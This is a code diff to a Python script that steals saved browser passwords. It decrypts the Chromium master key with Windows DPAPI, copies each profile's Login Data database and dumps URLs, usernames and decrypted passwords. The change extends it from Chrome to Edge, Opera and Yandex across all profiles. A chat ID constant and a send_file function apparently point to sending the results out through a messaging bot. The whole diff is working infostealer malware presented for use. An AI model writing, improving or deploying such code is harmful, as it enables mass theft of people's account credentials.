@@ -8,8 +8,13 @@ CHAT_ID = "6967502281"
 def get_key(state_path):
     with open(state_path, "r", encoding="utf-8") as f:
         ls = json.load(f)
-    enc = base64.b64decode(ls["os_crypt"]["encrypted_key"])[5:]
-    return win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1]
+    if "os_crypt" not in ls or "encrypted_key" not in ls["os_crypt"]:
+        return None
+    try:
+        enc = base64.b64decode(ls["os_crypt"]["encrypted_key"])[5:]
+        return win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1]
+    except Exception:
+        return None
 
 def dec(enc, key):
     try:
@@ -20,25 +25,41 @@ def dec(enc, key):
 
 def grab_passwords():
     local = os.environ["LOCALAPPDATA"]
-    state = os.path.join(local, "Google", "Chrome", "User Data", "Local State")
-    if not os.path.exists(state):
-        return "Chrome not found"
-    key = get_key(state)
+    browsers = {
+        "Chrome": os.path.join(local, "Google", "Chrome", "User Data"),
+        "Edge": os.path.join(local, "Microsoft", "Edge", "User Data"),
+        "Opera": os.path.join(local, "Opera Software", "Opera Stable"),
+        "Yandex": os.path.join(local, "Yandex", "YandexBrowser", "User Data")
+    }
     out = []
-    for prof in ["Default", "Profile 1", "Profile 2"]:
-        db = os.path.join(local, "Google", "Chrome", "User Data", prof, "Login Data")
-        if not os.path.exists(db):
+    for b_name, b_path in browsers.items():
+        state = os.path.join(b_path, "Local State")
+        if not os.path.exists(state):
             continue
-        tmp = os.path.join(tempfile.gettempdir(), f"_{prof}.db")
-        shutil.copy2(db, tmp)
-        con = sqlite3.connect(tmp)
-        cur = con.cursor()
-        cur.execute("SELECT origin_url, username_value, password_value FROM logins")
-        for url, user, enc in cur.fetchall():
-            if enc:
-                out.append(f"{url} | {user} | {dec(enc, key)}")
-        con.close()
-        os.remove(tmp)
+        key = get_key(state)
+        if not key:
+            continue
+        for folder in os.listdir(b_path):
+            if folder == "Local State" or not os.path.isdir(os.path.join(b_path, folder)):
+                continue
+            db = os.path.join(b_path, folder, "Login Data")
+            if not os.path.exists(db):
+                continue
+            tmp = os.path.join(tempfile.gettempdir(), f"_{folder}.db")
+            try:
+                shutil.copy2(db, tmp)
+                con = sqlite3.connect(tmp)
+                cur = con.cursor()
+                cur.execute("SELECT origin_url, username_value, password_value FROM logins")
+                for url, user, enc in cur.fetchall():
+                    if enc:
+                        out.append(f"[{b_name}] {url} | {user} | {dec(enc, key)}")
+                con.close()
+                os.remove(tmp)
+            except:
+                pass
+    if not out:
+        return "Паролей не найдено."
     return "\n".join(out)
 
 def send_file(path, name):
